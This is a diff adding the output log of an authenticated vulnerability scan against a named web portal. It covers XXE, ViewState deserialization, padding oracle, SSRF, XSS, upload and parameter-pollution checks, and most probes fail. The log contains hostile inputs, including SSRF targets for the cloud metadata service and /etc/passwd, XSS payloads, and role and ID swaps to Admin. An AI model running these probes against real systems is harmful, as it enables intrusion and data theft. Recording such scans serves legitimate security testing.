@@ -1,0 +1,170 @@
+========================================
+Exploiting Known Vulnerabilities
+Target: https://portal.cloudcampus24.com
+Date: Sat Jan 24 11:35:47 UTC 2026
+========================================
+
+[+] Logging in...
+[+] Authenticated
+
+[1] Testing XML External Entity (XXE) Vulnerabilities
+======================================================
+[*] Testing XXE on: /api/upload
+Status: 404
+Status: 404
+Status: 404
+Status: 404
+[*] Testing XXE on: /UserProfile/Update
+Status: 404
+Status: 404
+Status: 404
+Status: 404
+[*] Testing XXE on: /Result/Process
+Status: 404
+Status: 404
+Status: 404
+Status: 404
+[*] Testing XXE on: /Admin/Import
+Status: 404
+Status: 404
+Status: 404
+Status: 404
+
+[2] Testing .NET ViewState Deserialization
+===========================================
+[*] Analyzing ViewState...
+ViewState: ...
+ViewStateGenerator: 
+EventValidation: ...
+
+[*] Testing for CVE-2020-0688 (ViewState MAC bypass)...
+[*] Testing with machine key: CB2721ABDAF8E9DC516D...
+[*] Testing with machine key: F6D51EA1F8F8B8F8C8B8...
+
+[3] Testing Padding Oracle Attack (MS10-070)
+=============================================
+[*] Auth Cookie: ...
+[*] Testing padding oracle responses...
+Modified byte 0: HTTP 302, Size: 0
+Modified byte 1: HTTP 302, Size: 0
+Modified byte 2: HTTP 302, Size: 0
+Modified byte 3: HTTP 302, Size: 0
+Modified byte 4: HTTP 302, Size: 0
+Modified byte 5: HTTP 302, Size: 0
+
+[4] Testing IIS Short Name Disclosure (CVE-2015-1635)
+=======================================================
+[*] Testing: /*~1*/a.aspx
+Status: 400
+[*] Testing: /a*~1*/a.aspx
+Status: 400
+[*] Testing: /web~1.con
+Status: 404
+[*] File/directory might exist: /web~1.con
+[*] Testing: /admin~1
+Status: 404
+[*] File/directory might exist: /admin~1
+[*] Testing: /passw~1.txt
+Status: 404
+[*] File/directory might exist: /passw~1.txt
+
+[5] Testing ASP.NET Debug Mode
+===============================
+[*] Checking trace.axd...
+Status: 403
+
+[6] Testing Server-Side Request Forgery (SSRF)
+================================================
+[*] Testing SSRF via URL parameters...
+[*] Testing target: http://localhost:80
+Response time: 1s
+[*] Testing target: http://127.0.0.1:80
+Response time: 1s
+[*] Testing target: http://127.0.0.1:1433
+Response time: 1s
+[*] Testing target: http://169.254.169.254/latest/meta-data/
+Response time: 1s
+[*] Testing target: file:///C:/Windows/win.ini
+Response time: 1s
+[*] Testing target: file:///etc/passwd
+Response time: 0s
+
+[7] Testing Request Validation Bypass
+=======================================
+[*] Testing payload: <img src=x onerror=alert(1)>...
+[*] Testing payload: <<SCRIPT>alert('XSS')//<</SCRI...
+[*] Testing payload: <IMG SRC="javascript:alert('XS...
+[*] Testing payload: %00<script>alert(1)</script>...
+
+[8] Testing .NET Remoting Endpoints
+====================================
+[*] Checking: /RemotingService.rem
+Status: 404
+[*] Checking: /Services/RemoteService.rem
+Status: 404
+[*] Checking: /api/remoting
+Status: 404
+
+[9] Testing File Upload Vulnerabilities
+========================================
+[*] Testing upload on: /Upload/File
+ASPX upload response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+Double extension response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+[*] Testing upload on: /UserProfile/UploadPhoto
+ASPX upload response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+Double extension response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+[*] Testing upload on: /Admin/UploadDocument
+ASPX upload response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+Double extension response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+[*] Testing upload on: /Result/ImportCSV
+ASPX upload response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+Double extension response: <!DOCTYPE html>
+<html>
+    <head>
+        <title>The resource cannot be found.</title>
+        <
+
+[10] Testing Bootstrap 3.3.7 XSS (CVE-2019-8331)
+=================================================
+
+[11] Testing jQuery 3.3.1 DOM XSS
+===================================
+
+[12] Testing HTTP Parameter Pollution
+=======================================
+[*] Testing: ?id=DHA570292@dcc&id=Admin@dcc
+[*] Testing: ?id=DHA570292@dcc&userId=Admin@dcc
+[*] Testing: ?role=Student&role=Admin
+
+========================================
+Known Vulnerability Testing Complete
+Results saved to: known_vuln_results.txt
+========================================
